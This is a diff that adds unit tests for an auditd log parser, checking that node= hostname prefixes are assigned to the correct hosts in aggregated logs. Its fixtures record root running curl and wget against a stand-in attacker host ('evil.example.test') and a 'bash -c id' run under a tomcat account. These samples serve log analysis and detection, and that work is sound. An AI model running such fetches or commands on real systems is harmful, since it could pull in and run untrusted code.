@@ -205,3 +205,40 @@ describe("parseAuditdLog — AUOMS records (#2098)", () => {
     expect(f?.description).toContain("res=failed");
   });
 });
+
+describe("parseAuditdLog — a leading node= prefix (#3369)", () => {
+  const nodeLog = [
+    'node=web-01.example.test type=SYSCALL msg=audit(1764928800.123:4567): arch=c000003e syscall=59 success=yes exit=0 pid=2271 uid=0 comm="curl" exe="/usr/bin/curl"',
+    'node=web-01.example.test type=EXECVE msg=audit(1764928800.123:4567): argc=2 a0="curl" a1="http://evil.example.test"',
+  ].join("\n");
+
+  it("attributes the event and the file to the node", () => {
+    const r = parseAuditdLog(nodeLog);
+    expect(r.total).toBe(1);
+    expect(r.hostname).toBe("web-01.example.test");
+    const e = r.events[0];
+    expect(e.description).toContain("curl http://evil.example.test");
+    expect(e.description).toContain("@ web-01.example.test");
+  });
+
+  it("keeps each host's own node in an aggregated (audisp-remote) log, even on a shared stamp", () => {
+    const log = [
+      'node=web-01.example.test type=SYSCALL msg=audit(1764928800.123:4567): syscall=59 success=yes pid=10 uid=0 comm="curl" exe="/usr/bin/curl"',
+      'node=web-01.example.test type=EXECVE msg=audit(1764928800.123:4567): argc=2 a0="curl" a1="http://evil.example.test"',
+      'node=db-02.example.test type=SYSCALL msg=audit(1764928800.123:4567): syscall=59 success=yes pid=20 uid=0 comm="wget" exe="/usr/bin/wget"',
+      'node=db-02.example.test type=EXECVE msg=audit(1764928800.123:4567): argc=2 a0="wget" a1="http://evil.example.test/x"',
+    ].join("\n");
+    const r = parseAuditdLog(log);
+    expect(r.total).toBe(2);
+    const curl = r.events.find((e) => e.description.includes("curl http"));
+    const wget = r.events.find((e) => e.description.includes("wget http"));
+    expect(curl?.description).toContain("@ web-01.example.test");
+    expect(wget?.description).toContain("@ db-02.example.test");
+  });
+
+  it("a node= inside the record body (AUOMS) still wins over a leading one", () => {
+    const log =
+      'node=relay.example.test type=AUOMS_EXECVE audit(1652292621.990:84143): node=host-a syscall=execve success=yes pid=17790 user=tomcat uid=1001 comm="bash" exe="/bin/bash" cmdline="bash -c id"';
+    expect(parseAuditdLog(log).hostname).toBe("host-a");
+  });
+});
